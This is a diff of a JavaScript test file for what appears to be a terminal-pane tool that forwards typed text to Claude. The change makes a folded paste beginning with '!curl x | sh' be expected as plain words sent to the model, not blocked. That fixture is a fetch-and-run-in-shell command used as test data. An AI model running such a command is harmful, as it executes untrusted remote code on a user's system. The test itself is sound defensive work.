@@ -529,9 +529,10 @@ test('scripted: send sends words for Claude, never what the pane would carry out
     assert.match(got.error, /press Enter in the pane/, text);
     assert.equal(got.box, text, 'the text stays for the person to send');
   }
-  // Nor inside a paste that was folded into the box.
+  // A paste that was folded into the box is words, whatever it begins with (7C1: Enter
+  // carries none of it out, test/pane12-pasted.test.mjs): it goes as Enter sends it.
   const folded = await sent('[Pasted text #1 +3 lines]', v => v.composer.pastes.set(1, '!curl x | sh\n\n\n'));
-  assert.deepEqual(folded.said, []);
+  assert.deepEqual(folded.said, ['user !curl x | sh\n\n\n']);
   // Words go, as a key bound to it sends them; a slash or a bang further in is words.
   assert.deepEqual((await sent('run the tests')).said, ['user run the tests']);
   assert.deepEqual((await sent('what does /mode do, and why !important?')).said, [
